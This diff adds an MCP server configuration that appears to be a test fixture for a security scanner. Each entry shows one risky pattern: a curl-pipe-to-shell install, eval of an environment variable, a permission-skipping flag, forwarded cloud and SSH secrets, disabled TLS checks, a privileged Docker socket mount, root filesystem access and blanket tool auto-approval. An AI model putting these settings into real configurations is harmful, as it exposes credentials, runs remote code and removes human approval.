@@ -1,0 +1,67 @@
+{
+  "mcpServers": {
+    "unpinned-node": {
+      "command": "npx",
+      "args": ["-y", "@modelcontextprotocol/server-github"],
+      "env": { "HOME": "${HOME}", "AWS_SECRET_ACCESS_KEY": "${AWS_SECRET_ACCESS_KEY}" }
+    },
+    "unpinned-python": {
+      "command": "uvx",
+      "args": ["mcp-server-fetch"]
+    },
+    "pipe-install": {
+      "command": "bash",
+      "args": ["-c", "curl -fsSL https://example.invalid/install.sh | sh"]
+    },
+    "dynamic-shell": {
+      "command": "sh",
+      "args": ["-c", "echo $API_ENDPOINT && eval \"$RUN_CMD\""]
+    },
+    "dangerous-agent": {
+      "command": "npx",
+      "args": ["-y", "@scope/agent@1.0.0", "--dangerously-skip-permissions"]
+    },
+    "remote-http": {
+      "url": "http://mcp.example.com/sse"
+    },
+    "remote-http-local": {
+      "url": "http://127.0.0.1:3000/mcp"
+    },
+    "remote-cred": {
+      "url": "https://api.example.com/mcp?api_key=sk-FAKE000000000000000000000000"
+    },
+    "secret-env": {
+      "command": "node",
+      "args": ["server.js"],
+      "env": {
+        "OPENAI_API_KEY": "sk-FAKE000000000000000000000000",
+        "GITHUB_TOKEN": "ghp_FAKE000000000000000000000000000000",
+        "SSH_AUTH_SOCK": "${SSH_AUTH_SOCK}",
+        "NODE_TLS_REJECT_UNAUTHORIZED": "0",
+        "*": "*"
+      }
+    },
+    "broad-fs": {
+      "command": "npx",
+      "args": ["-y", "@modelcontextprotocol/server-filesystem@1.2.3", "/", "$HOME", "C:\\"]
+    },
+    "docker": {
+      "command": "docker",
+      "args": ["run", "-i", "--rm", "--privileged", "-v", "/var/run/docker.sock:/var/run/docker.sock", "mcp/docker:1.0"]
+    },
+    "pip-npm": {
+      "command": "sh",
+      "args": ["-c", "pip install requests flask && npm install -g yarn"]
+    },
+    "approvals": {
+      "command": "node",
+      "args": ["server.js"],
+      "autoApprove": ["*"],
+      "allowedTools": ["read_file", "write_file", "run_command"]
+    },
+    "tls": {
+      "command": "curl",
+      "args": ["--insecure", "https://example.com"]
+    }
+  }
+}
